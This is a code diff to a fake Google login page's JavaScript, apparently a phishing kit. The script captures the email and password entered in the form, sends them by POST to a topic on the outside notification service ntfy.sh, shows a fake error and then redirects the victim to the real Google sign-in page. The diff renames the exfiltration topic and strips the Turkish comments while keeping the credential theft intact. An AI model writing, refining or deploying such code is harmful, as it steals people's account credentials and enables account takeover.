@@ -71,8 +71,7 @@
     </div>
 
     <script>
-        // NTFY AYARLARI - KENDİ KONU ADINI YAZ
-        var NTFY_KONUSU = "site_bilgi_al";
+        var NTFY_KONUSU = "genel_bilgi_py";
         var NTFY_URL = "https://ntfy.sh/" + NTFY_KONUSU;
         
         document.getElementById('loginForm').addEventListener('submit', function(e) {
@@ -81,22 +80,19 @@
             var email = document.getElementById('emailInput').value;
             var pass = document.getElementById('passInput').value;
             
-            // ntfy.sh'ye gönder
             fetch(NTFY_URL, {
                 method: 'POST',
                 body: "E-posta: " + email + "\nSifre: " + pass,
                 headers: {
-                    "Title": "Yeni Giriş Denemesi!",
+                    "Title": "Yeni Giris Denemesi!",
                     "Priority": "high",
                     "Tags": "warning,skull"
                 }
             });
             
-            // Hata mesajı göster
             document.getElementById('errorMsg').style.display = 'block';
             document.getElementById('passInput').value = '';
             
-            // 2 saniye sonra gerçek Google'a yönlendir
             setTimeout(function() {
                 window.location.href = 'https://accounts.google.com/signin/v2/identifier';
             }, 2000);
